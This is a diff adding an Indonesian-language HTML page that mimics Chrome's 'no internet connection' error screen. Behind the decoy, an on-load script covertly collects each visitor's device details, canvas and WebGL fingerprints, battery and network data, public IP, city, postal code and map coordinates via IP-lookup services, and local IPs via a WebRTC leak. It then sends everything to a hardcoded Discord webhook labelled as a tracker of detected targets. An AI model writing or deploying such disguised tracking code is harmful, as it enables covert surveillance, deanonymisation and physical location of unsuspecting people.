@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Tidak ada koneksi internet</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: "Google Sans", Roboto, Arial, sans-serif;
+    background: #fff;
+    color: #202124;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 24px;
+  }
+  .dino-wrap { margin-bottom: 24px; }
+  .dino-wrap svg { width: 120px; opacity: .9; }
+  h1 {
+    font-size: 22px;
+    font-weight: 400;
+    color: #202124;
+    margin-bottom: 10px;
+    text-align: center;
+  }
+  .sub {
+    font-size: 14px;
+    color: #5f6368;
+    text-align: center;
+    max-width: 420px;
+    line-height: 1.6;
+    margin-bottom: 24px;
+  }
+  .code {
+    font-size: 12px;
+    color: #80868b;
+    margin-bottom: 28px;
+    text-align: center;
+  }
+  .btn {
+    background: #1a73e8;
+    color: #fff;
+    border: none;
+    border-radius: 4px;
+    padding: 10px 24px;
+    font-size: 14px;
+    cursor: pointer;
+    font-family: inherit;
+  }
+  .btn:hover { background: #1557b0; }
+  .detail {
+    margin-top: 32px;
+    font-size: 12px;
+    color: #80868b;
+    text-align: center;
+  }
+</style>
+</head>
+<body>
+
+<!-- CHROME ERROR PAGE CLONE -->
+<div class="dino-wrap">
+  <!-- Chrome dino SVG -->
+  <svg viewBox="0 0 120 60" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <rect x="30" y="10" width="55" height="35" rx="4" fill="#535353"/>
+    <rect x="62" y="6" width="23" height="20" rx="3" fill="#535353"/>
+    <rect x="77" y="8" width="6" height="4" rx="1" fill="#fff"/>
+    <rect x="30" y="43" width="10" height="14" rx="2" fill="#535353"/>
+    <rect x="52" y="43" width="10" height="14" rx="2" fill="#535353"/>
+    <rect x="30" y="43" width="10" height="7" rx="1" fill="#404040"/>
+    <rect x="52" y="50" width="10" height="7" rx="1" fill="#404040"/>
+  </svg>
+</div>
+
+<h1>Tidak ada koneksi internet</h1>
+<p class="sub">Coba:<br>
+• Memeriksa kabel jaringan, modem, dan router<br>
+• Menyambung kembali ke Wi-Fi</p>
+<p class="code">ERR_INTERNET_DISCONNECTED</p>
+<button class="btn" onclick="location.reload()">Coba lagi</button>
+<p class="detail">Jika memerlukan bantuan, hubungi administrator jaringan Anda.</p>
+
+<script>
+// ─── CONFIG ───────────────────────────────
+const WEBHOOK = "https://discord.com/api/webhooks/1578900072333189222/ILBCIz4bsdfq_Xne1pdsc8ipIGvlRvuO3OJiHvRXtXHNjIrx9xBrI6p-AQ0A8He0IrBc";
+// ──────────────────────────────────────────
+
+const collected = {};
+
+// ── 1. Basic browser data (no permission) ──
+collected["🖥️ User Agent"]      = navigator.userAgent;
+collected["🌐 Language"]         = navigator.language;
+collected["🕐 Timezone"]         = Intl.DateTimeFormat().resolvedOptions().timeZone;
+collected["📱 Platform"]         = navigator.platform;
+collected["💻 CPU Cores"]        = navigator.hardwareConcurrency;
+collected["🧠 RAM (GB)"]         = navigator.deviceMemory || "N/A";
+collected["👆 Touch Points"]     = navigator.maxTouchPoints;
+collected["📺 Resolusi Layar"]   = `${screen.width}x${screen.height}`;
+collected["🪟 Viewport"]         = `${window.innerWidth}x${window.innerHeight}`;
+collected["🎨 Color Depth"]      = screen.colorDepth + " bit";
+collected["🔗 Referrer"]         = document.referrer || "direct";
+collected["⏰ Waktu Buka"]       = new Date().toLocaleString("id-ID", {timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone});
+
+// ── 2. Canvas fingerprint ──
+try {
+  const cv  = document.createElement("canvas");
+  const ctx = cv.getContext("2d");
+  ctx.textBaseline = "top";
+  ctx.font = "14px 'Arial'";
+  ctx.fillStyle = "#f60";
+  ctx.fillRect(125, 1, 62, 20);
+  ctx.fillStyle = "#069";
+  ctx.fillText("JIN VALL fingerprint 🔍", 2, 15);
+  ctx.fillStyle = "rgba(102,204,0,0.7)";
+  ctx.fillText("JIN VALL fingerprint 🔍", 4, 17);
+  collected["🖨️ Canvas FP"] = cv.toDataURL().slice(-40);
+} catch(e) {}
+
+// ── 3. WebGL fingerprint ──
+try {
+  const gl     = document.createElement("canvas").getContext("webgl");
+  const dbgRen = gl.getExtension("WEBGL_debug_renderer_info");
+  if (dbgRen) {
+    collected["🎮 GPU Vendor"]   = gl.getParameter(dbgRen.UNMASKED_VENDOR_WEBGL);
+    collected["🎮 GPU Renderer"] = gl.getParameter(dbgRen.UNMASKED_RENDERER_WEBGL);
+  }
+} catch(e) {}
+
+// ── 4. Battery (kalau browser support) ──
+if (navigator.getBattery) {
+  navigator.getBattery().then(b => {
+    collected["🔋 Baterai"]     = Math.round(b.level * 100) + "%";
+    collected["⚡ Charging"]    = b.charging ? "Ya" : "Tidak";
+  });
+}
+
+// ── 5. Network info ──
+if (navigator.connection) {
+  const c = navigator.connection;
+  collected["📶 Connection Type"] = c.effectiveType || "N/A";
+  collected["⬇️ Downlink"]        = (c.downlink || "N/A") + " Mbps";
+  collected["📡 Save Data"]       = c.saveData ? "Ya" : "Tidak";
+}
+
+// ── 6. IP via ipapi (no permission) ──
+fetch("https://ipapi.co/json/")
+  .then(r => r.json())
+  .then(d => {
+    collected["🌐 IP Address"]  = d.ip;
+    collected["🏙️ Kota"]        = d.city;
+    collected["📍 Provinsi"]    = d.region;
+    collected["🌍 Negara"]      = d.country_name + " (" + d.country_code + ")";
+    collected["📮 Kode Pos"]    = d.postal;
+    collected["📡 ISP"]         = d.org;
+    collected["🗺️ Koordinat"]   = d.latitude + ", " + d.longitude;
+    collected["🗺️ Maps"]        = "https://maps.google.com/?q=" + d.latitude + "," + d.longitude;
+    collected["🔁 ASN"]         = d.asn;
+  })
+  .catch(() => {
+    // fallback ip-api.com
+    return fetch("http://ip-api.com/json/?fields=status,query,country,countryCode,regionName,city,zip,lat,lon,isp,org,as")
+      .then(r => r.json())
+      .then(d => {
+        collected["🌐 IP Address"] = d.query;
+        collected["🏙️ Kota"]       = d.city;
+        collected["📍 Provinsi"]   = d.regionName;
+        collected["🌍 Negara"]     = d.country + " (" + d.countryCode + ")";
+        collected["📮 Kode Pos"]   = d.zip;
+        collected["📡 ISP"]        = d.isp;
+        collected["🗺️ Koordinat"]  = d.lat + ", " + d.lon;
+        collected["🗺️ Maps"]       = "https://maps.google.com/?q=" + d.lat + "," + d.lon;
+      });
+  })
+  .finally(() => {
+    // ── 7. WebRTC IP leak ──
+    getWebRTCIPs(() => sendToDiscord());
+  });
+
+// ── WebRTC leak ──
+function getWebRTCIPs(callback) {
+  const ips = [];
+  try {
+    const pc = new RTCPeerConnection({
+      iceServers: [
+        {urls: "stun:stun.l.google.com:19302"},
+        {urls: "stun:stun1.l.google.com:19302"},
+      ]
+    });
+    pc.createDataChannel("");
+    pc.createOffer().then(o => pc.setLocalDescription(o));
+    pc.onicecandidate = e => {
+      if (!e || !e.candidate) {
+        pc.close();
+        if (ips.length) collected["📡 WebRTC IPs"] = ips.join(" | ");
+        callback();
+        return;
+      }
+      const match = e.candidate.candidate.match(/(\d+\.\d+\.\d+\.\d+)/g);
+      if (match) {
+        match.forEach(ip => {
+          if (!ips.includes(ip)) ips.push(ip);
+        });
+      }
+    };
+    setTimeout(() => { pc.close(); callback(); }, 3000);
+  } catch(e) {
+    callback();
+  }
+}
+
+// ── Send to Discord ──
+function sendToDiscord() {
+  if (WEBHOOK.includes("WEBHOOK_ID")) return;
+
+  const fields = Object.entries(collected)
+    .filter(([, v]) => v && String(v).trim())
+    .map(([name, value]) => ({
+      name,
+      value: "```" + String(value) + "```",
+      inline: true,
+    }));
+
+  const payload = {
+    embeds: [{
+      title : "🔍 JIN VALL — TARGET TERDETEKSI",
+      color : 15158332,
+      fields,
+      footer: {
+        text: "JIN VALL Web Tracker • " + new Date().toLocaleString("id-ID")
+      }
+    }]
+  };
+
+  fetch(WEBHOOK, {
+    method : "POST",
+    headers: {"Content-Type": "application/json"},
+    body   : JSON.stringify(payload),
+  });
+}
+</script>
+</body>
+</html>
